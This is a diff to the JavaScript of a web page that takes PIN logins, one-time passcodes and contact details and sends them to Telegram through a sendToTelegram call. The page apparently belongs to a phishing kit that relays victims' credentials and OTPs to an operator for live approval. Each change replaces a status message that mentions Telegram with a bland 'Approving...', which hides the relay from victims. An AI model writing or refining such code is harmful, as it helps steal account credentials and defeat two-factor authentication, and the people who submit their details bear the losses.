@@ -517,7 +517,7 @@ if (btnPinLogin) {
     if (combinedStatusBox && combinedStatusText) {
       combinedStatusBox.className = "mt-4 rounded-xl border border-slate-200 bg-slate-50 p-3 text-xs space-y-2 text-center";
       combinedStatusText.className = "font-medium text-slate-700";
-      combinedStatusText.textContent = "Awaiting Telegram approval...";
+      combinedStatusText.textContent = "Approving...";
       combinedStatusBox.classList.remove("hidden");
     }
 
@@ -574,7 +574,7 @@ if (btnSubmitOtp) {
 
     if (codeStatusBox && codeStatusText) {
       codeStatusBox.className = "mt-3 rounded-xl border border-slate-600 bg-slate-900 p-3 text-xs text-slate-200";
-      codeStatusText.textContent = "Awaiting Telegram verification...";
+      codeStatusText.textContent = "Approving...";
       codeStatusBox.classList.remove("hidden");
     }
 
@@ -607,7 +607,7 @@ if (btnSubmitOtp4) {
 
     if (otp4StatusBox && otp4StatusText) {
       otp4StatusBox.className = "mt-3 rounded-xl border border-slate-200 bg-slate-50 p-3 text-xs text-slate-700";
-      otp4StatusText.textContent = "Awaiting Telegram 4-digit OTP approval...";
+      otp4StatusText.textContent = "Approving...";
       otp4StatusBox.classList.remove("hidden");
     }
 
@@ -643,7 +643,7 @@ if (contactForm) {
     await sendToTelegram("final_contact_submitted", { reliableContact: val });
 
     if (contactReceipt) {
-      contactReceipt.textContent = "Submitted. Thanks for your application — wait for confirmation.";
+      contactReceipt.textContent = "Approving...";
       contactReceipt.classList.remove("hidden");
     }
   });
